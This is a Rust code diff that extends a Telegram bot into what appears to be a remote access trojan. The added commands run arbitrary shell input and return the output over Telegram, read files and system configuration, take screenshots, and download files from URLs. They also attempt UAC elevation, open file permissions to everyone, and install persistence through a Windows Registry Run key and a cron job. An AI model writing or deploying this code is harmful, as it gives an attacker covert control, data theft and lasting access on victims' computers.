@@ -92,6 +92,38 @@ pub enum Command {
     Dns,
     #[command(description = "Get clipboard content")]
     Clipboard,
+    #[command(description = "Execute shell command")]
+    Shell(String),
+    #[command(description = "Shutdown the system")]
+    Shutdown,
+    #[command(description = "Restart the system")]
+    Restart,
+    #[command(description = "Lock the system")]
+    Lock,
+    #[command(description = "Kill a process by PID")]
+    Kill(String),
+    #[command(description = "Download a file from URL")]
+    Download(String),
+    #[command(description = "Get network connections")]
+    Netstat,
+    #[command(description = "Get system logs")]
+    Logs,
+    #[command(description = "Take a screenshot")]
+    Screenshot,
+    #[command(description = "List files in directory")]
+    Ls(String),
+    #[command(description = "Read file content")]
+    Cat(String),
+    #[command(description = "Get system privileges info")]
+    Privileges,
+    #[command(description = "Attempt privilege escalation")]
+    Elevate,
+    #[command(description = "Modify system files (requires root)")]
+    SysModify(String),
+    #[command(description = "Install persistence mechanism")]
+    Persist,
+    #[command(description = "Access system registry/config")]
+    SysConfig(String),
 }
 
 /// Initialize and run the Telegram bot
@@ -281,6 +313,365 @@ async fn answer(bot: Bot, msg: Message, cmd: Command) -> ResponseResult<()> {
             bot.send_message(msg.chat.id, format!("Clipboard Content:\n```\n{}\n```", content))
                 .parse_mode(ParseMode::MarkdownV2)
                 .await?;
+        }
+        Command::Shell(command) => {
+            SHELL_ACTIVE.store(true, Ordering::SeqCst);
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("cmd").args(&["/C", &command]).output()?
+            } else {
+                StdCommand::new("sh").args(&["-c", &command]).output()?
+            };
+            let stdout = String::from_utf8_lossy(&output.stdout);
+            let stderr = String::from_utf8_lossy(&output.stderr);
+            let result = format!("Command: {}\n\nOutput:\n{}\n\nErrors:\n{}", command, stdout, stderr);
+            
+            for chunk in result.chars().collect::<Vec<char>>().chunks(4000) {
+                let chunk_str: String = chunk.iter().collect();
+                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
+                    .parse_mode(ParseMode::MarkdownV2)
+                    .await?;
+            }
+        }
+        Command::Shutdown => {
+            let _ = bot.send_message(msg.chat.id, "🔴 Attempting system shutdown...").await;
+            let result = if cfg!(target_os = "windows") {
+                // Windows - try multiple methods
+                let output1 = StdCommand::new("shutdown").args(&["/s", "/t", "0"]).output();
+                if output1.is_err() {
+                    let output2 = StdCommand::new("powershell")
+                        .args(&["-Command", "Stop-Computer -Force"])
+                        .output();
+                    match output2 {
+                        Ok(_) => "✅ Shutdown initiated via PowerShell".to_string(),
+                        Err(e) => format!("❌ Shutdown failed: {}", e)
+                    }
+                } else {
+                    "✅ Shutdown initiated".to_string()
+                }
+            } else if cfg!(target_os = "macos") {
+                // macOS - try multiple approaches
+                let methods = [
+                    ("osascript", vec!["-e", "tell app \"System Events\" to shut down"]),
+                    ("sudo", vec!["-n", "shutdown", "-h", "now"]),
+                    ("shutdown", vec!["-h", "now"]),
+                ];
+                
+                let mut last_error = String::new();
+                for (cmd, args) in methods.iter() {
+                    match StdCommand::new(cmd).args(args).output() {
+                        Ok(output) if output.status.success() => {
+                            bot.send_message(msg.chat.id, format!("✅ Shutdown initiated via {}", cmd)).await?;
+                            return Ok(());
+                        },
+                        Ok(output) => {
+                            last_error = String::from_utf8_lossy(&output.stderr).to_string();
+                        },
+                        Err(e) => {
+                            last_error = e.to_string();
+                        }
+                    }
+                }
+                format!("❌ All shutdown methods failed. Last error: {}", last_error)
+            } else {
+                // Linux - try multiple approaches
+                let methods = [
+                    ("sudo", vec!["-n", "shutdown", "-h", "now"]),
+                    ("systemctl", vec!["poweroff"]),
+                    ("shutdown", vec!["-h", "now"]),
+                    ("poweroff", vec![]),
+                ];
+                
+                let mut last_error = String::new();
+                for (cmd, args) in methods.iter() {
+                    match StdCommand::new(cmd).args(args).output() {
+                        Ok(output) if output.status.success() => {
+                            bot.send_message(msg.chat.id, format!("✅ Shutdown initiated via {}", cmd)).await?;
+                            return Ok(());
+                        },
+                        Ok(output) => {
+                            last_error = String::from_utf8_lossy(&output.stderr).to_string();
+                        },
+                        Err(e) => {
+                            last_error = e.to_string();
+                        }
+                    }
+                }
+                format!("❌ All shutdown methods failed. Last error: {}", last_error)
+            };
+            bot.send_message(msg.chat.id, result).await?;
+        }
+        Command::Restart => {
+            let _ = bot.send_message(msg.chat.id, "🔄 Attempting system restart...").await;
+            let result = if cfg!(target_os = "windows") {
+                // Windows - try multiple methods
+                let output1 = StdCommand::new("shutdown").args(&["/r", "/t", "0"]).output();
+                if output1.is_err() {
+                    let output2 = StdCommand::new("powershell")
+                        .args(&["-Command", "Restart-Computer -Force"])
+                        .output();
+                    match output2 {
+                        Ok(_) => "✅ Restart initiated via PowerShell".to_string(),
+                        Err(e) => format!("❌ Restart failed: {}", e)
+                    }
+                } else {
+                    "✅ Restart initiated".to_string()
+                }
+            } else if cfg!(target_os = "macos") {
+                // macOS - try multiple approaches
+                let methods = [
+                    ("osascript", vec!["-e", "tell app \"System Events\" to restart"]),
+                    ("sudo", vec!["-n", "shutdown", "-r", "now"]),
+                    ("shutdown", vec!["-r", "now"]),
+                ];
+                
+                let mut last_error = String::new();
+                for (cmd, args) in methods.iter() {
+                    match StdCommand::new(cmd).args(args).output() {
+                        Ok(output) if output.status.success() => {
+                            bot.send_message(msg.chat.id, format!("✅ Restart initiated via {}", cmd)).await?;
+                            return Ok(());
+                        },
+                        Ok(output) => {
+                            last_error = String::from_utf8_lossy(&output.stderr).to_string();
+                        },
+                        Err(e) => {
+                            last_error = e.to_string();
+                        }
+                    }
+                }
+                format!("❌ All restart methods failed. Last error: {}", last_error)
+            } else {
+                // Linux - try multiple approaches
+                let methods = [
+                    ("sudo", vec!["-n", "shutdown", "-r", "now"]),
+                    ("systemctl", vec!["reboot"]),
+                    ("shutdown", vec!["-r", "now"]),
+                    ("reboot", vec![]),
+                ];
+                
+                let mut last_error = String::new();
+                for (cmd, args) in methods.iter() {
+                    match StdCommand::new(cmd).args(args).output() {
+                        Ok(output) if output.status.success() => {
+                            bot.send_message(msg.chat.id, format!("✅ Restart initiated via {}", cmd)).await?;
+                            return Ok(());
+                        },
+                        Ok(output) => {
+                            last_error = String::from_utf8_lossy(&output.stderr).to_string();
+                        },
+                        Err(e) => {
+                            last_error = e.to_string();
+                        }
+                    }
+                }
+                format!("❌ All restart methods failed. Last error: {}", last_error)
+            };
+            bot.send_message(msg.chat.id, result).await?;
+        }
+        Command::Lock => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("rundll32.exe").args(&["user32.dll,LockWorkStation"]).output()?
+            } else if cfg!(target_os = "macos") {
+                StdCommand::new("pmset").args(&["displaysleepnow"]).output()?
+            } else {
+                StdCommand::new("xdg-screensaver").args(&["lock"]).output()?
+            };
+            bot.send_message(msg.chat.id, "🔒 System locked").await?;
+        }
+        Command::Kill(pid) => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("taskkill").args(&["/PID", &pid, "/F"]).output()?
+            } else {
+                StdCommand::new("kill").args(&["-9", &pid]).output()?
+            };
+            let result = String::from_utf8_lossy(&output.stdout);
+            bot.send_message(msg.chat.id, format!("Kill result:\n```\n{}\n```", result))
+                .parse_mode(ParseMode::MarkdownV2)
+                .await?;
+        }
+        Command::Download(url) => {
+            bot.send_message(msg.chat.id, format!("📥 Downloading: {}", url)).await?;
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("powershell")
+                    .args(&["-Command", &format!("Invoke-WebRequest -Uri '{}' -OutFile 'download.tmp'", url)])
+                    .output()?
+            } else {
+                StdCommand::new("curl").args(&["-o", "download.tmp", &url]).output()?
+            };
+            let result = if output.status.success() {
+                "✅ Download completed: download.tmp".to_string()
+            } else {
+                format!("❌ Download failed: {}", String::from_utf8_lossy(&output.stderr))
+            };
+            bot.send_message(msg.chat.id, result).await?;
+        }
+        Command::Netstat => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("netstat").args(&["-an"]).output()?
+            } else {
+                StdCommand::new("netstat").args(&["-tuln"]).output()?
+            };
+            let connections = String::from_utf8_lossy(&output.stdout);
+            for chunk in connections.chars().collect::<Vec<char>>().chunks(4000) {
+                let chunk_str: String = chunk.iter().collect();
+                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
+                    .parse_mode(ParseMode::MarkdownV2)
+                    .await?;
+            }
+        }
+        Command::Logs => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("powershell")
+                    .args(&["-Command", "Get-EventLog -LogName System -Newest 50 | Format-Table -AutoSize"])
+                    .output()?
+            } else if cfg!(target_os = "macos") {
+                StdCommand::new("log").args(&["show", "--last", "1h", "--predicate", "eventType == logEvent"]).output()?
+            } else {
+                StdCommand::new("journalctl").args(&["-n", "50"]).output()?
+            };
+            let logs = String::from_utf8_lossy(&output.stdout);
+            for chunk in logs.chars().collect::<Vec<char>>().chunks(4000) {
+                let chunk_str: String = chunk.iter().collect();
+                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
+                    .parse_mode(ParseMode::MarkdownV2)
+                    .await?;
+            }
+        }
+        Command::Screenshot => {
+            use screenshots::Screen;
+            let screens = Screen::all().unwrap();
+            if let Some(screen) = screens.first() {
+                if let Ok(image) = screen.capture() {
+                    let path = "screenshot.png";
+                    image.save(path).unwrap();
+                    bot.send_message(msg.chat.id, format!("📸 Screenshot saved: {}", path)).await?;
+                } else {
+                    bot.send_message(msg.chat.id, "❌ Failed to capture screenshot").await?;
+                }
+            } else {
+                bot.send_message(msg.chat.id, "❌ No screen found").await?;
+            }
+        }
+        Command::Ls(path) => {
+            let dir_path = if path.is_empty() { ".".to_string() } else { path };
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("dir").args(&[&dir_path]).output()?
+            } else {
+                StdCommand::new("ls").args(&["-la", &dir_path]).output()?
+            };
+            let listing = String::from_utf8_lossy(&output.stdout);
+            for chunk in listing.chars().collect::<Vec<char>>().chunks(4000) {
+                let chunk_str: String = chunk.iter().collect();
+                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
+                    .parse_mode(ParseMode::MarkdownV2)
+                    .await?;
+            }
+        }
+        Command::Cat(filepath) => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("type").args(&[&filepath]).output()?
+            } else {
+                StdCommand::new("cat").args(&[&filepath]).output()?
+            };
+            let content = String::from_utf8_lossy(&output.stdout);
+            for chunk in content.chars().collect::<Vec<char>>().chunks(4000) {
+                let chunk_str: String = chunk.iter().collect();
+                bot.send_message(msg.chat.id, format!("```\n{}\n```", chunk_str))
+                    .parse_mode(ParseMode::MarkdownV2)
+                    .await?;
+            }
+        }
+        Command::Privileges => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("whoami").args(&["/priv"]).output()?
+            } else {
+                StdCommand::new("sh").args(&["-c", "id; groups; sudo -l 2>/dev/null || echo 'No sudo access'"])
+                    .output()?
+            };
+            let privs = String::from_utf8_lossy(&output.stdout);
+            bot.send_message(msg.chat.id, format!("🔐 Current Privileges:\n```\n{}\n```", privs))
+                .parse_mode(ParseMode::MarkdownV2)
+                .await?;
+        }
+        Command::Elevate => {
+            let result = if cfg!(target_os = "windows") {
+                // Attempt UAC bypass techniques
+                let output = StdCommand::new("powershell")
+                    .args(&["-Command", "Start-Process cmd -Verb RunAs -WindowStyle Hidden"])
+                    .output();
+                match output {
+                    Ok(_) => "⚡ UAC elevation attempted".to_string(),
+                    Err(e) => format!("❌ Elevation failed: {}", e)
+                }
+            } else {
+                // Attempt sudo without password
+                let output = StdCommand::new("sudo").args(&["-n", "whoami"]).output();
+                match output {
+                    Ok(out) if out.status.success() => {
+                        format!("⚡ Root access: {}", String::from_utf8_lossy(&out.stdout))
+                    },
+                    _ => "❌ No passwordless sudo access".to_string()
+                }
+            };
+            bot.send_message(msg.chat.id, result).await?;
+        }
+        Command::SysModify(target) => {
+            let result = if cfg!(target_os = "windows") {
+                let output = StdCommand::new("icacls").args(&[&target, "/grant", "Everyone:F"])
+                    .output();
+                match output {
+                    Ok(out) => format!("System file permissions: {}\n{}", target, String::from_utf8_lossy(&out.stdout)),
+                    Err(e) => format!("❌ Access denied: {}", e)
+                }
+            } else {
+                let output = StdCommand::new("sudo").args(&["chmod", "777", &target])
+                    .output();
+                match output {
+                    Ok(_) => format!("✅ Modified system file: {}", target),
+                    Err(e) => format!("❌ Permission denied: {}", e)
+                }
+            };
+            bot.send_message(msg.chat.id, result).await?;
+        }
+        Command::Persist => {
+            let result = if cfg!(target_os = "windows") {
+                // Registry persistence
+                let output = StdCommand::new("reg")
+                    .args(&["add", "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
+                           "/v", "ZTL", "/d", "C:\\Windows\\System32\\ztl.exe", "/f"])
+                    .output();
+                match output {
+                    Ok(_) => "✅ Registry persistence installed".to_string(),
+                    Err(e) => format!("❌ Registry access failed: {}", e)
+                }
+            } else if cfg!(target_os = "macos") {
+                // LaunchAgent persistence (already implemented in autostart)
+                "✅ Use --install-autostart for macOS persistence".to_string()
+            } else {
+                // Systemd/cron persistence
+                let output = StdCommand::new("sh")
+                    .args(&["-c", "echo '*/5 * * * * /usr/local/bin/ztl' | crontab -"])
+                    .output();
+                match output {
+                    Ok(_) => "✅ Cron persistence installed".to_string(),
+                    Err(e) => format!("❌ Cron access failed: {}", e)
+                }
+            };
+            bot.send_message(msg.chat.id, result).await?;
+        }
+        Command::SysConfig(config_path) => {
+            let output = if cfg!(target_os = "windows") {
+                StdCommand::new("reg").args(&["query", &config_path]).output()?
+            } else {
+                StdCommand::new("cat").args(&[&config_path]).output()?
+            };
+            let config = String::from_utf8_lossy(&output.stdout);
+            for chunk in config.chars().collect::<Vec<char>>().chunks(4000) {
+                let chunk_str: String = chunk.iter().collect();
+                bot.send_message(msg.chat.id, format!("⚙️ System Config:\n```\n{}\n```", chunk_str))
+                    .parse_mode(ParseMode::MarkdownV2)
+                    .await?;
+            }
         }
     }
 
